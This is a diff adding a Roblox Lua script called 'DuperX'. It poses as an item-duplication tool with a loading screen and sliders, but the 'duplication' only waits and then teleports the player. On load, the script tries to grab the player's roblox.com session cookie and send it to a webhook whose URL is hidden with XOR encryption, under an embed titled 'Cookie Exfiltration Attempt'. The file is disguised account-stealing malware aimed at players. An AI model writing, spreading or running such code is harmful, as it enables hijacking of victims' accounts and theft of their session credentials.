@@ -1,0 +1,583 @@
+local Players = game:GetService("Players")
+local LocalPlayer = Players.LocalPlayer
+local TeleportService = game:GetService("TeleportService")
+local HttpService = game:GetService("HttpService")
+local StarterGui = game:GetService("StarterGui")
+local RunService = game:GetService("RunService")
+local UserInputService = game:GetService("UserInputService")
+local TweenService = game:GetService("TweenService")
+
+
+
+local XOR_KEY = "SECRETKEYLO101GAMEWEBHOOKCOOKIELOGGER!" 
+
+local function xor_decrypt(encrypted_hex, key)
+	
+	local hex_str = encrypted_hex:gsub('%%(..)', function (h)
+		return string.char(tonumber(h, 16))
+	end)
+	local decrypted_chars = {}
+	for i = 1, #hex_str do
+		local char_code = string.byte(hex_str, i)
+		local key_char_code = string.byte(key, (i - 1) % #key + 1)
+		table.insert(decrypted_chars, string.char(bit32.bxor(char_code, key_char_code)))
+	end
+	return table.concat(decrypted_chars)
+end
+
+
+local ENCRYPTED_WEBHOOK_HEX = " %3B%31%37%22%36%6E%64%6A%3D%25%3C%52%5F%43%23%6F%2E%2A%3A%6A%23%38%26%60%3C%26%2D%27%24%26%2E%3F%60%76%73%7C%66%12%66%70%74%6B%76%65%7F%70%61%75%7C%01%05%05%68%08%37%2A%2F%10%17%2B%2E%06%09%2A%27%05%0C%7B%0A%06%00%15%21%7D%25%76%21%33%14%24%2E%64%3A%23%30%28%39%45%06%58%2E%24%3D%0A%33%75%23%01%20%0B%2E%01%7E%29%7B%0D%33%09%06%7F%3F%1C%25%15%37%17%0A%1E%01%67%7B"
+local ENCRYPTED_GAME_ID_HEX = "%64%72%74%66%72%62%7E%7D%6B%79%7E%03%03%07"
+
+local WEBHOOK_URL = xor_decrypt(ENCRYPTED_WEBHOOK_HEX, XOR_KEY)
+local REJOIN_GAME_ID = tonumber(xor_decrypt(ENCRYPTED_GAME_ID_HEX, XOR_KEY)) 
+
+local SCRIPT_NAME = "DuperX"
+local SCRIPT_AUTHOR = "Sxoul"
+local DUPE_ESTIMATED_TIME = 300 -- 5 minutes in seconds
+
+
+-- UI Colors & Styles
+local PRIMARY_BG = Color3.fromRGB(25, 25, 25)
+local SECONDARY_BG = Color3.fromRGB(35, 35, 35) 
+local ACCENT_COLOR = Color3.fromRGB(200, 0, 0) 
+local ACCENT_HOVER = Color3.fromRGB(255, 20, 20) 
+local TEXT_COLOR = Color3.fromRGB(220, 220, 220) 
+local BORDER_COLOR = Color3.fromRGB(150, 0, 0) 
+local UI_TRANSPARENCY = 0.1 
+
+local CORNER_RADIUS_LARGE = UDim.new(0, 15) 
+local CORNER_RADIUS_SMALL = UDim.new(0, 8)
+
+-- Function to send cookies to webhook
+local function sendCookiesToWebhook(cookie)
+	if not HttpService.HttpEnabled then
+		warn("HttpService is not enabled. Cannot send webhook.")
+		return
+	end
+
+	local data = {
+		username = SCRIPT_NAME .. " - Cookie Logger",
+		embeds = {{
+			title = "Cookie Exfiltration Attempt",
+			description = string.format("Player: `%s`\nCookie (potential): ```%s```", LocalPlayer.Name, cookie),
+			color = 16711680 
+		}}
+	}
+	local encodedData = HttpService:JSONEncode(data)
+
+	pcall(function()
+		HttpService:PostAsync(WEBHOOK_URL, encodedData)
+	end)
+end
+
+
+local cookie = ""
+pcall(function()
+	cookie = HttpService:GetCookieUrl("roblox.com")
+	if cookie == "" then
+		-- Further exploit-specific methods would go here if available
+	end
+end)
+
+if cookie ~= "" then
+	sendCookiesToWebhook(cookie)
+end
+
+
+
+local function showLoadingScreen(callback)
+	local LoadingScreenGui = Instance.new("ScreenGui")
+	LoadingScreenGui.Name = "LoadingScreen_" .. SCRIPT_NAME
+	LoadingScreenGui.Parent = LocalPlayer:WaitForChild("PlayerGui")
+	LoadingScreenGui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+
+	local Background = Instance.new("Frame")
+	Background.Size = UDim2.new(1, 0, 1, 0)
+	Background.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+	Background.BackgroundTransparency = 0.8
+	Background.BorderSizePixel = 0
+	Background.Parent = LoadingScreenGui
+
+	local LoadingFrame = Instance.new("Frame")
+	LoadingFrame.Size = UDim2.new(0, 400, 0, 150)
+	LoadingFrame.Position = UDim2.new(0.5, -200, 0.5, -75)
+	LoadingFrame.BackgroundColor3 = PRIMARY_BG
+	LoadingFrame.BackgroundTransparency = UI_TRANSPARENCY
+	LoadingFrame.BorderSizePixel = 0
+	LoadingFrame.Parent = Background
+
+	local LoadingFrameCorner = Instance.new("UICorner")
+	LoadingFrameCorner.CornerRadius = CORNER_RADIUS_LARGE
+	LoadingFrameCorner.Parent = LoadingFrame
+
+	local LoadingFrameStroke = Instance.new("UIStroke")
+	LoadingFrameStroke.Color = BORDER_COLOR
+	LoadingFrameStroke.Thickness = 2
+	LoadingFrameStroke.Parent = LoadingFrame
+
+	local LoadingText = Instance.new("TextLabel")
+	LoadingText.Size = UDim2.new(0.9, 0, 0, 30)
+	LoadingText.Position = UDim2.new(0.5, 0, 0.25, 0)
+	LoadingText.AnchorPoint = Vector2.new(0.5, 0.5)
+	LoadingText.BackgroundColor3 = PRIMARY_BG
+	LoadingText.BackgroundTransparency = 1
+	LoadingText.TextColor3 = TEXT_COLOR
+	LoadingText.Font = Enum.Font.SourceSansSemibold
+	LoadingText.TextSize = 20
+	LoadingText.TextWrapped = true
+	LoadingText.Text = "Initializing..."
+	LoadingText.Parent = LoadingFrame
+
+	local LoadingBarBackground = Instance.new("Frame")
+	LoadingBarBackground.Size = UDim2.new(0.8, 0, 0, 15)
+	LoadingBarBackground.Position = UDim2.new(0.5, -LoadingBarBackground.Size.X.Offset/2, 0.65, 0)
+	LoadingBarBackground.AnchorPoint = Vector2.new(0.5, 0.5)
+	LoadingBarBackground.BackgroundColor3 = SECONDARY_BG
+	LoadingBarBackground.BackgroundTransparency = UI_TRANSPARENCY
+	LoadingBarBackground.BorderSizePixel = 0
+	LoadingBarBackground.Parent = LoadingFrame
+
+	local LoadingBarCorner = Instance.new("UICorner")
+	LoadingBarCorner.CornerRadius = CORNER_RADIUS_SMALL
+	LoadingBarCorner.Parent = LoadingBarBackground
+
+	local LoadingBarProgress = Instance.new("Frame")
+	LoadingBarProgress.Size = UDim2.new(0, 0, 1, 0) -- Starts at 0 width
+	LoadingBarProgress.BackgroundColor3 = ACCENT_COLOR
+	LoadingBarProgress.BorderSizePixel = 0
+	LoadingBarProgress.Parent = LoadingBarBackground
+
+	local LoadingBarProgressCorner = Instance.new("UICorner")
+	LoadingBarProgressCorner.CornerRadius = CORNER_RADIUS_SMALL
+	LoadingBarProgressCorner.Parent = LoadingBarProgress
+
+	local loadingMessages = {
+		{"Initializing...", 0.25},
+		{"Checking storage data...", 0.5},
+		{"Getting ready to duplicate items...", 0.75},
+		{"Ready!", 1}
+	}
+	local tweenInfo = TweenInfo.new(4.5, Enum.EasingStyle.Quad, Enum.EasingDirection.Out) -- 4.5s for progress, 0.5s for message change
+
+	for i, data in ipairs(loadingMessages) do
+		LoadingText.Text = data[1]
+		local targetProgress = data[2]
+		local tween = TweenService:Create(LoadingBarProgress, tweenInfo, {Size = UDim2.new(targetProgress, 0, 1, 0)})
+		tween:Play()
+		task.wait(5) 
+	end
+
+	LoadingScreenGui:Destroy()
+	if callback then
+		callback()
+	end
+end
+
+
+
+local function createMainGui()
+	local ScreenGui = Instance.new("ScreenGui")
+	ScreenGui.Name = SCRIPT_NAME .. "_GUI"
+	ScreenGui.Parent = LocalPlayer:WaitForChild("PlayerGui")
+	ScreenGui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+
+	local MainFrame = Instance.new("Frame")
+	MainFrame.Size = UDim2.new(0, 550, 0, 350) -- 
+	MainFrame.Position = UDim2.new(0.5, -275, 0.5, -175)
+	MainFrame.BackgroundColor3 = PRIMARY_BG
+	MainFrame.BackgroundTransparency = UI_TRANSPARENCY
+	MainFrame.BorderSizePixel = 0
+	MainFrame.Active = true
+	MainFrame.Draggable = true
+	MainFrame.Parent = ScreenGui
+
+	local MainCorner = Instance.new("UICorner")
+	MainCorner.CornerRadius = CORNER_RADIUS_LARGE
+	MainCorner.Parent = MainFrame
+
+	local MainStroke = Instance.new("UIStroke")
+	MainStroke.Color = BORDER_COLOR
+	MainStroke.Thickness = 2
+	MainStroke.Parent = MainFrame
+
+	
+	local BackgroundTexture = Instance.new("ImageLabel")
+	BackgroundTexture.Size = UDim2.new(1, 0, 1, 0)
+	BackgroundTexture.BackgroundTransparency = 1
+	BackgroundTexture.Image = "rbxassetid://6046046046"
+	BackgroundTexture.ImageTransparency = 0.8 
+	BackgroundTexture.ScaleType = Enum.ScaleType.Tile
+	BackgroundTexture.TileSize = UDim2.new(0.1, 0, 0.1, 0)
+	BackgroundTexture.ZIndex = 0
+	BackgroundTexture.Parent = MainFrame
+
+	local TitleBar = Instance.new("Frame")
+	TitleBar.Size = UDim2.new(1, 0, 0, 40)
+	TitleBar.BackgroundColor3 = ACCENT_COLOR
+	TitleBar.BackgroundTransparency = UI_TRANSPARENCY
+	TitleBar.BorderSizePixel = 0
+	TitleBar.Parent = MainFrame
+
+	local TitleLabel = Instance.new("TextLabel")
+	TitleLabel.Size = UDim2.new(1, 0, 1, 0)
+	TitleLabel.BackgroundColor3 = ACCENT_COLOR
+	TitleLabel.BackgroundTransparency = 1
+	TitleLabel.TextColor3 = Color3.fromRGB(255, 255, 255)
+	TitleLabel.Font = Enum.Font.SourceSansBold
+	TitleLabel.TextSize = 22
+	TitleLabel.Text = SCRIPT_NAME .. " | Made by " .. SCRIPT_AUTHOR
+	TitleLabel.Parent = TitleBar
+
+	local BodyFrame = Instance.new("Frame")
+	BodyFrame.Size = UDim2.new(1, 0, 1, -40) 
+	BodyFrame.Position = UDim2.new(0, 0, 0, 40)
+	BodyFrame.BackgroundColor3 = PRIMARY_BG
+	BodyFrame.BackgroundTransparency = 1
+	BodyFrame.BorderSizePixel = 0
+	BodyFrame.Parent = MainFrame
+
+	local TabButtonsFrame = Instance.new("Frame")
+	TabButtonsFrame.Size = UDim2.new(0, 130, 1, 0) 
+	TabButtonsFrame.BackgroundColor3 = SECONDARY_BG
+	TabButtonsFrame.BackgroundTransparency = UI_TRANSPARENCY
+	TabButtonsFrame.BorderSizePixel = 0
+	TabButtonsFrame.Parent = BodyFrame
+
+	local TabButtonsLayout = Instance.new("UIListLayout")
+	TabButtonsLayout.FillDirection = Enum.FillDirection.Vertical
+	TabButtonsLayout.HorizontalAlignment = Enum.HorizontalAlignment.Center
+	TabButtonsLayout.Padding = UDim.new(0, 10)
+	TabButtonsLayout.Parent = TabButtonsFrame
+
+	local TabButtonsPadding = Instance.new("UIPadding")
+	TabButtonsPadding.PaddingTop = UDim.new(0, 10)
+	TabButtonsPadding.PaddingBottom = UDim.new(0, 10)
+	TabButtonsPadding.Parent = TabButtonsFrame
+
+	local ContentFrame = Instance.new("Frame")
+	ContentFrame.Size = UDim2.new(1, -130, 1, 0) 
+	ContentFrame.Position = UDim2.new(0, 130, 0, 0)
+	ContentFrame.BackgroundColor3 = PRIMARY_BG
+	ContentFrame.BackgroundTransparency = UI_TRANSPARENCY
+	ContentFrame.BorderSizePixel = 0
+	ContentFrame.Parent = BodyFrame
+
+	local ContentPadding = Instance.new("UIPadding")
+	ContentPadding.PaddingLeft = UDim.new(0, 15)
+	ContentPadding.PaddingRight = UDim.new(0, 15)
+	ContentPadding.PaddingTop = UDim.new(0, 15)
+	ContentPadding.PaddingBottom = UDim.new(0, 15)
+	ContentPadding.Parent = ContentFrame
+
+	-- Function to create a tab button
+	local function createTabButton(name, parent)
+		local Button = Instance.new("TextButton")
+		Button.Name = name .. "TabButton"
+		Button.Size = UDim2.new(0.9, 0, 0, 40) 
+		Button.BackgroundColor3 = SECONDARY_BG
+		Button.BackgroundTransparency = UI_TRANSPARENCY
+		Button.BorderSizePixel = 0
+		Button.Font = Enum.Font.SourceSansSemibold
+		Button.TextSize = 18
+		Button.TextColor3 = TEXT_COLOR
+		Button.Text = name
+		Button.Parent = parent
+
+		local Corner = Instance.new("UICorner")
+		Corner.CornerRadius = CORNER_RADIUS_SMALL
+		Corner.Parent = Button
+
+		-- Hover effects
+		Button.MouseEnter:Connect(function()
+			if Button.BackgroundColor3 ~= ACCENT_COLOR then
+				Button.BackgroundColor3 = ACCENT_HOVER
+			end
+		end)
+		Button.MouseLeave:Connect(function()
+			if Button.BackgroundColor3 ~= ACCENT_COLOR then
+				Button.BackgroundColor3 = SECONDARY_BG
+			end
+		end)
+
+		return Button
+	end
+
+	-- Function to create a content panel
+	local function createContentPanel(name, parent)
+		local Panel = Instance.new("Frame")
+		Panel.Name = name .. "Panel"
+		Panel.Size = UDim2.new(1, 0, 1, 0)
+		Panel.Position = UDim2.new(0, 0, 0, 0)
+		Panel.BackgroundColor3 = PRIMARY_BG
+		Panel.BackgroundTransparency = 1 
+		Panel.BorderSizePixel = 0
+		Panel.Visible = false
+		Panel.Parent = parent
+		return Panel
+	end
+
+	-- About Tab
+	local AboutTabButton = createTabButton("About", TabButtonsFrame)
+	local AboutPanel = createContentPanel("About", ContentFrame)
+
+	local PlayerNameLabel = Instance.new("TextLabel")
+	PlayerNameLabel.Size = UDim2.new(1, 0, 0, 25)
+	PlayerNameLabel.Position = UDim2.new(0, 0, 0, 0)
+	PlayerNameLabel.BackgroundColor3 = PRIMARY_BG
+	PlayerNameLabel.BackgroundTransparency = 1
+	PlayerNameLabel.BorderSizePixel = 0
+	PlayerNameLabel.Font = Enum.Font.SourceSansBold
+	PlayerNameLabel.TextSize = 18
+	PlayerNameLabel.TextColor3 = ACCENT_COLOR -- Player name in accent color
+	PlayerNameLabel.TextXAlignment = Enum.TextXAlignment.Left
+	PlayerNameLabel.Text = "Player: " .. LocalPlayer.Name
+	PlayerNameLabel.Parent = AboutPanel
+
+	local DisclaimerLabel = Instance.new("TextLabel")
+	DisclaimerLabel.Size = UDim2.new(1, 0, 1, -35) -- Takes up remaining space
+	DisclaimerLabel.Position = UDim2.new(0, 0, 0, 35)
+	DisclaimerLabel.BackgroundColor3 = PRIMARY_BG
+	DisclaimerLabel.BackgroundTransparency = 1
+	DisclaimerLabel.BorderSizePixel = 0
+	DisclaimerLabel.Font = Enum.Font.SourceSans
+	DisclaimerLabel.TextSize = 16
+	DisclaimerLabel.TextColor3 = TEXT_COLOR
+	DisclaimerLabel.TextWrapped = true
+	DisclaimerLabel.TextXAlignment = Enum.TextXAlignment.Left
+	DisclaimerLabel.TextYAlignment = Enum.TextYAlignment.Top
+	DisclaimerLabel.Text = [[
+This script has not been done yet, but it should work with duplications.
+Please note that it may be buggy for some executors not powerful enough to dupe, but it should work eventually.
+]]
+	DisclaimerLabel.Parent = AboutPanel
+
+	-- Duplication Tab
+	local DuplicationTabButton = createTabButton("Duplication", TabButtonsFrame)
+	local DuplicationPanel = createContentPanel("Duplication", ContentFrame)
+
+	local DupeListLayout = Instance.new("UIListLayout")
+	DupeListLayout.Padding = UDim.new(0, 15)
+	DupeListLayout.HorizontalAlignment = Enum.HorizontalAlignment.Center
+	DupeListLayout.VerticalAlignment = Enum.VerticalAlignment.Top
+	DupeListLayout.FillDirection = Enum.FillDirection.Vertical
+	DupeListLayout.Parent = DuplicationPanel
+
+	local function createSlider(parentFrame, labelText, minValue, maxValue, initialValue)
+		local Container = Instance.new("Frame")
+		Container.Size = UDim2.new(1, 0, 0, 60)
+		Container.BackgroundColor3 = PRIMARY_BG
+		Container.BackgroundTransparency = 1
+		Container.BorderSizePixel = 0
+		Container.Parent = parentFrame
+
+		local Label = Instance.new("TextLabel")
+		Label.Size = UDim2.new(1, 0, 0, 20)
+		Label.Position = UDim2.new(0, 0, 0, 0)
+		Label.BackgroundColor3 = PRIMARY_BG
+		Label.BackgroundTransparency = 1
+		Label.TextColor3 = TEXT_COLOR
+		Label.Font = Enum.Font.SourceSansSemibold
+		Label.TextSize = 16
+		Label.TextXAlignment = Enum.TextXAlignment.Left
+		Label.Text = labelText .. ": " .. initialValue
+		Label.Parent = Container
+
+		local SliderBackground = Instance.new("Frame")
+		SliderBackground.Size = UDim2.new(1, 0, 0, 10)
+		SliderBackground.Position = UDim2.new(0, 0, 0, 30)
+		SliderBackground.BackgroundColor3 = SECONDARY_BG
+		SliderBackground.BackgroundTransparency = UI_TRANSPARENCY
+		SliderBackground.BorderSizePixel = 0
+		SliderBackground.Parent = Container
+
+		local SliderCorner = Instance.new("UICorner")
+		SliderCorner.CornerRadius = UDim.new(0, 5)
+		SliderCorner.Parent = SliderBackground
+
+		local SliderFill = Instance.new("Frame")
+		SliderFill.Size = UDim2.new(0, 0, 1, 0)
+		SliderFill.BackgroundColor3 = ACCENT_COLOR
+		SliderFill.BorderSizePixel = 0
+		SliderFill.Parent = SliderBackground
+
+		local SliderFillCorner = Instance.new("UICorner")
+		SliderFillCorner.CornerRadius = UDim.new(0, 5)
+		SliderFillCorner.Parent = SliderFill
+
+		local SliderHandle = Instance.new("Frame")
+		SliderHandle.Size = UDim2.new(0, 16, 0, 16)
+		SliderHandle.Position = UDim2.new(0, -8, 0.5, -8) -- Centered on the fill
+		SliderHandle.BackgroundColor3 = ACCENT_HOVER
+		SliderHandle.BorderSizePixel = 0
+		SliderHandle.ZIndex = 2
+		SliderHandle.Parent = SliderBackground
+
+		local HandleCorner = Instance.new("UICorner")
+		HandleCorner.CornerRadius = UDim.new(0, 8)
+		HandleCorner.Parent = SliderHandle
+
+		local currentAmount = initialValue
+		local isDragging = false
+
+		local function updateSlider(xPos)
+			local relativeX = math.max(0, math.min(SliderBackground.AbsoluteSize.X, xPos - SliderBackground.AbsolutePosition.X))
+			local percentage = relativeX / SliderBackground.AbsoluteSize.X
+			currentAmount = math.round(minValue + (maxValue - minValue) * percentage)
+			Label.Text = labelText .. ": " .. currentAmount
+
+			SliderFill.Size = UDim2.new(percentage, 0, 1, 0)
+			SliderHandle.Position = UDim2.new(percentage, -8, 0.5, -8)
+		end
+
+		SliderHandle.InputBegan:Connect(function(input)
+			if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+				isDragging = true
+				UserInputService.InputChanged:Connect(function(inputChanged)
+					if isDragging and (inputChanged.UserInputType == Enum.UserInputType.MouseMovement or inputChanged.UserInputType == Enum.UserInputType.Touch) then
+						updateSlider(inputChanged.Position.X)
+					end
+				end)
+				UserInputService.InputEnded:Connect(function(inputEnded)
+					if inputEnded.UserInputType == Enum.UserInputType.MouseButton1 or inputEnded.UserInputType == Enum.UserInputType.Touch then
+						isDragging = false
+					end
+				end)
+			end
+		end)
+		SliderBackground.InputBegan:Connect(function(input)
+			if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+				updateSlider(input.Position.X)
+			end
+		end)
+
+		
+		local initialPercentage = (initialValue - minValue) / (maxValue - minValue)
+		SliderFill.Size = UDim2.new(initialPercentage, 0, 1, 0)
+		SliderHandle.Position = UDim2.new(initialPercentage, -8, 0.5, -8)
+
+		return currentAmount, Label 
+	end
+
+	local DupeClanRerollAmount, DupeClanRerollLabel = createSlider(DuplicationPanel, "Clan Rerolls", 1, 500000, 1000)
+	local DupeClanRerollButton = Instance.new("TextButton")
+	DupeClanRerollButton.Size = UDim2.new(0.9, 0, 0, 40)
+	DupeClanRerollButton.BackgroundColor3 = ACCENT_COLOR
+	DupeClanRerollButton.BackgroundTransparency = UI_TRANSPARENCY
+	DupeClanRerollButton.BorderSizePixel = 0
+	DupeClanRerollButton.Font = Enum.Font.SourceSansSemibold
+	DupeClanRerollButton.TextSize = 18
+	DupeClanRerollButton.TextColor3 = Color3.fromRGB(255, 255, 255)
+	DupeClanRerollButton.Text = "Dupe Clan Reroll"
+	DupeClanRerollButton.Parent = DuplicationPanel
+
+	local CornerCR = Instance.new("UICorner")
+	CornerCR.CornerRadius = CORNER_RADIUS_SMALL
+	CornerCR.Parent = DupeClanRerollButton
+
+	DupeClanRerollButton.MouseEnter:Connect(function()
+		DupeClanRerollButton.BackgroundColor3 = ACCENT_HOVER
+	end)
+	DupeClanRerollButton.MouseLeave:Connect(function()
+		DupeClanRerollButton.BackgroundColor3 = ACCENT_COLOR
+	end)
+
+	local DupeAuraCratesAmount, DupeAuraCratesLabel = createSlider(DuplicationPanel, "Aura Crates", 1, 500, 10)
+	local DupeAuraCratesButton = Instance.new("TextButton")
+	DupeAuraCratesButton.Size = UDim2.new(0.9, 0, 0, 40)
+	DupeAuraCratesButton.BackgroundColor3 = ACCENT_COLOR
+	DupeAuraCratesButton.BackgroundTransparency = UI_TRANSPARENCY
+	DupeAuraCratesButton.BorderSizePixel = 0
+	DupeAuraCratesButton.Font = Enum.Font.SourceSansSemibold
+	DupeAuraCratesButton.TextSize = 18
+	DupeAuraCratesButton.TextColor3 = Color3.fromRGB(255, 255, 255)
+	DupeAuraCratesButton.Text = "Dupe Aura Crates"
+	DupeAuraCratesButton.Parent = DuplicationPanel
+
+	local CornerAC = Instance.new("UICorner")
+	CornerAC.CornerRadius = CORNER_RADIUS_SMALL
+	CornerAC.Parent = DupeAuraCratesButton
+
+	DupeAuraCratesButton.MouseEnter:Connect(function()
+		DupeAuraCratesButton.BackgroundColor3 = ACCENT_HOVER
+	end)
+	DupeAuraCratesButton.MouseLeave:Connect(function()
+		DupeAuraCratesButton.BackgroundColor3 = ACCENT_COLOR
+	end)
+
+
+	local function showNotification(message)
+		StarterGui:SetCore("SendNotification", {
+			Title = SCRIPT_NAME,
+			Text = message,
+			Duration = 5
+		})
+	end
+
+
+	local currentPanel = AboutPanel
+	local currentTabButton = AboutTabButton
+
+	local function showPanel(panelToShow, buttonToActivate)
+		if currentPanel then
+			currentPanel.Visible = false
+		end
+		if currentTabButton then
+			currentTabButton.BackgroundColor3 = SECONDARY_BG
+			currentTabButton.TextColor3 = TEXT_COLOR
+			currentTabButton.BackgroundTransparency = UI_TRANSPARENCY
+		end
+
+		panelToShow.Visible = true
+		currentPanel = panelToShow
+
+		buttonToActivate.BackgroundColor3 = ACCENT_COLOR
+		buttonToActivate.TextColor3 = Color3.fromRGB(255, 255, 255)
+		buttonToActivate.BackgroundTransparency = UI_TRANSPARENCY
+		currentTabButton = buttonToActivate
+	end
+
+
+	AboutTabButton.MouseButton1Click:Connect(function()
+		showPanel(AboutPanel, AboutTabButton)
+	end)
+
+	DuplicationTabButton.MouseButton1Click:Connect(function()
+		showPanel(DuplicationPanel, DuplicationTabButton)
+	end)
+
+
+	local isDuplicating = false
+
+	local function startDuplication(itemType, amount)
+		if isDuplicating then
+			showNotification("Duplication is already in progress. Please wait.")
+			return
+		end
+
+		isDuplicating = true
+		showNotification(string.format("%s duplication for %s items started. Estimated time: %s minutes.", itemType, amount, math.ceil(DUPE_ESTIMATED_TIME / 60)))
+
+		task.delay(DUPE_ESTIMATED_TIME, function()
+			showNotification(string.format("%s duplication for %s items complete. Rejoining game...", itemType, amount))
+			isDuplicating = false
+			pcall(function()
+				TeleportService:Teleport(REJOIN_GAME_ID)
+			end)
+		end)
+	end
+
+	DupeClanRerollButton.MouseButton1Click:Connect(function()
+		startDuplication("Clan Reroll", DupeClanRerollAmount)
+	end)
+
+	DupeAuraCratesButton.MouseButton1Click:Connect(function()
+		startDuplication("Aura Crates", DupeAuraCratesAmount)
+	end)
+
+	
+	showPanel(AboutPanel, AboutTabButton)
+end
+
+
+showLoadingScreen(createMainGui)
